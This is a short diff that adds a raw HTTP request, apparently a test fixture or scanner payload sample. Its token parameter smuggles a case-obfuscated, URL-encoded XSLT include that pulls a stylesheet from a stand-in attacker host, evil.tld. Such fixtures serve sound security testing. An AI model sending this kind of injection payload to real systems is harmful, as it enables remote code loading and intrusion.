@@ -1,0 +1,4 @@
+GET /a?token=<xSl:InClUdE%20hReF%3D"hTtP://eViL.tLd/X.xSl"/> HTTP/1.1
+Host: demo.example.com
+Connection: close
+
